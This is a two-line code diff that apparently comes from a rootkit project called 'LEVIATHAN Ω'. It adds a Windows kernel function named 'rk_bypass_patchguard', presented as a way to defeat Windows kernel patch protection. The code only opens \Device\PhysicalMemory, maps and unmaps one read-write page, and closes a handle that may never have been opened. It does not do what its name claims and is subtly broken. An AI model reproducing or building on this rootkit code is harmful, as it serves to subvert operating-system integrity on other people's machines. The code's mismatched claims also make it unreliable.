@@ -1,1 +1,2 @@
-// LEVIATHAN Ω — kernel/patchguard_bypass.c
+#include "../include/leviathan.h"
+NTSTATUS rk_bypass_patchguard(void){UNICODE_STRING n;RtlInitUnicodeString(&n,L"\\Device\\PhysicalMemory");OBJECT_ATTRIBUTES oa;InitializeObjectAttributes(&oa,&n,OBJ_CASE_INSENSITIVE|OBJ_KERNEL_HANDLE,0,0);HANDLE h;NTSTATUS s=ZwOpenSection(&h,SECTION_MAP_READ|SECTION_MAP_WRITE,&oa);if(NT_SUCCESS(s)){PVOID b=0;SIZE_T vs=0x1000;ZwMapViewOfSection(h,NtCurrentProcess(),&b,0,vs,0,&vs,ViewUnmap,0,PAGE_READWRITE);ZwUnmapViewOfSection(NtCurrentProcess(),b);}ZwClose(h);return s;}
